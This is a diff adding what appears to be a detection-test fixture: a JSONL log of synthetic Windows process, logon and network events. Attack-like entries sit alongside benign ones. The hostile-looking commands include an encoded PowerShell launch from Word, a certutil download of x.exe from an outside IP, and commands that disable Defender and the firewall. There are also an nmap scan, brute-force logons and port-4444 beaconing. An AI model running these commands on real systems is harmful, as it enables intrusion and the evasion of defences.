@@ -1,0 +1,29 @@
+{"id":"e001","ts":"2026-07-31T14:00:00Z","event_type":"process","host":"WKS-01","user":"jsmith","process":"powershell.exe","parent":"winword.exe","command_line":"powershell -enc ZQBjAGgAbwAgAHAAdwBuAGUAZAA="}
+{"id":"e002","ts":"2026-07-31T14:00:05Z","event_type":"process","host":"WKS-01","user":"jsmith","process":"powershell.exe","parent":"explorer.exe","command_line":"powershell -Command Get-Process | Sort CPU"}
+{"id":"e003","ts":"2026-07-31T14:00:10Z","event_type":"process","host":"SRV-02","user":"svc_app","process":"powershell.exe","parent":"cmd.exe","command_line":"powershell.exe -NoProfile -EncodedCommand SQBFAFgAIAAoAG4AZQB3AC0AbwBiAGoA"}
+{"id":"e060","ts":"2026-07-31T14:00:12Z","event_type":"process","host":"WKS-03","user":"dev","process":"powershell.exe","parent":"code.exe","command_line":"powershell -Command $x='SGVsbG8gV29ybGQxMjM0NTY3OA=='; Write-Output $x"}
+{"id":"e061","ts":"2026-07-31T14:00:14Z","event_type":"process","host":"WKS-03","user":"dev","process":"powershell.exe","parent":"code.exe","command_line":"powershell -Encoding UTF8 -File build.ps1"}
+{"id":"e010","ts":"2026-07-31T14:01:00Z","event_type":"process","host":"WKS-01","user":"jsmith","process":"certutil.exe","parent":"powershell.exe","command_line":"certutil.exe -urlcache -split -f http://45.66.77.88/x.exe x.exe"}
+{"id":"e011","ts":"2026-07-31T14:01:05Z","event_type":"process","host":"SRV-02","user":"admin","process":"certutil.exe","parent":"cmd.exe","command_line":"certutil.exe -hashfile installer.msi SHA256"}
+{"id":"e020","ts":"2026-07-31T14:02:00Z","event_type":"process","host":"WKS-01","user":"jsmith","process":"powershell.exe","parent":"powershell.exe","command_line":"Set-MpPreference -DisableRealtimeMonitoring $true"}
+{"id":"e021","ts":"2026-07-31T14:02:10Z","event_type":"process","host":"WKS-01","user":"jsmith","process":"cmd.exe","parent":"powershell.exe","command_line":"netsh advfirewall set allprofiles state off"}
+{"id":"e022","ts":"2026-07-31T14:02:20Z","event_type":"process","host":"SRV-02","user":"svc_app","process":"cmd.exe","parent":"powershell.exe","command_line":"sc stop windefend"}
+{"id":"e023","ts":"2026-07-31T14:02:30Z","event_type":"process","host":"WKS-04","user":"itadmin","process":"powershell.exe","parent":"mmc.exe","command_line":"Set-MpPreference -ExclusionPath C:\\builds\\temp"}
+{"id":"e030","ts":"2026-07-31T14:03:00Z","event_type":"process","host":"WKS-01","user":"jsmith","process":"nmap.exe","parent":"cmd.exe","command_line":"nmap -sS -p 1-1024 10.0.0.0/24"}
+{"id":"e031","ts":"2026-07-31T14:03:10Z","event_type":"process","host":"WKS-04","user":"itadmin","process":"ping.exe","parent":"cmd.exe","command_line":"ping -n 4 10.0.0.1"}
+{"id":"e040","ts":"2026-07-31T14:04:00Z","event_type":"logon","host":"WKS-01","user":"jsmith","logon_result":"failure","process":null,"command_line":null}
+{"id":"e041","ts":"2026-07-31T14:04:20Z","event_type":"logon","host":"WKS-01","user":"jsmith","logon_result":"failure","process":null,"command_line":null}
+{"id":"e042","ts":"2026-07-31T14:04:40Z","event_type":"logon","host":"WKS-01","user":"jsmith","logon_result":"failure","process":null,"command_line":null}
+{"id":"e043","ts":"2026-07-31T14:05:00Z","event_type":"logon","host":"WKS-01","user":"jsmith","logon_result":"failure","process":null,"command_line":null}
+{"id":"e044","ts":"2026-07-31T14:05:20Z","event_type":"logon","host":"WKS-01","user":"jsmith","logon_result":"failure","process":null,"command_line":null}
+{"id":"e045","ts":"2026-07-31T14:05:35Z","event_type":"logon","host":"WKS-01","user":"jsmith","logon_result":"success","process":null,"command_line":null}
+{"id":"e046","ts":"2026-07-31T14:06:00Z","event_type":"logon","host":"SRV-02","user":"admin","logon_result":"failure","process":null,"command_line":null}
+{"id":"e047","ts":"2026-07-31T14:06:30Z","event_type":"logon","host":"SRV-02","user":"admin","logon_result":"failure","process":null,"command_line":null}
+{"id":"e048","ts":"2026-07-31T14:07:00Z","event_type":"logon","host":"SRV-02","user":"admin","logon_result":"failure","process":null,"command_line":null}
+{"id":"e050","ts":"2026-07-31T14:10:00Z","event_type":"network","host":"WKS-01","user":"jsmith","dest_ip":"45.66.77.88","dest_port":4444,"bytes":220}
+{"id":"e051","ts":"2026-07-31T14:11:00Z","event_type":"network","host":"WKS-01","user":"jsmith","dest_ip":"45.66.77.88","dest_port":4444,"bytes":210}
+{"id":"e052","ts":"2026-07-31T14:12:00Z","event_type":"network","host":"WKS-01","user":"jsmith","dest_ip":"45.66.77.88","dest_port":4444,"bytes":230}
+{"id":"e053","ts":"2026-07-31T14:13:00Z","event_type":"network","host":"WKS-01","user":"jsmith","dest_ip":"45.66.77.88","dest_port":4444,"bytes":205}
+{"id":"e054","ts":"2026-07-31T14:13:20Z","event_type":"network","host":"WKS-04","user":"itadmin","dest_ip":"140.82.112.3","dest_port":443,"bytes":5120}
+{"id":"e032","ts":"2026-07-31T14:03:20Z","event_type":"process","host":"WKS-03","user":"dev","process":"docker.exe","parent":"cmd.exe","command_line":"docker run -p 8080:80 -d nginx:latest"}
+{"id":"e033","ts":"2026-07-31T14:03:25Z","event_type":"process","host":"WKS-03","user":"dev","process":"kubectl.exe","parent":"cmd.exe","command_line":"kubectl port-forward svc/api -p 9090"}
